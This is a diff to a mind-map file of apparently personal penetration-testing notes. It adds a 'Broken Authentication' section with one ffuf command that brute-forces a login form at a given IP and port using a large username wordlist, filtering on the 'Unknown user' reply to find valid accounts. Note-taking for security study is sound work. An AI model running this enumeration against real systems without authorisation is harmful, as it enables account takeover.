@@ -1574,5 +1574,11 @@
 </node>
 </node>
 </node>
+<node TEXT="Broken Authentication" POSITION="bottom_or_right" ID="ID_1920811801" CREATED="1798536132822" MODIFIED="1798536133414">
+<edge COLOR="#7c7c00"/>
+<node TEXT="Brute-Forcing Usernames" ID="ID_702906998" CREATED="1798536145960" MODIFIED="1798536152098">
+<node TEXT="ffuf -w /usr/share/wordlists/seclists/Usernames/xato-net-10-million-usernames.txt -u http://154.57.164.70:33083/index.php -X POST -H &quot;Content-Type: application/x-www-form-urlencoded&quot; -d &quot;username=FUZZ&amp;password=invalid&quot; -fr &quot;Unknown user&quot;" ID="ID_1131026429" CREATED="1798536153054" MODIFIED="1798536174906"/>
+</node>
+</node>
 </node>
 </map>
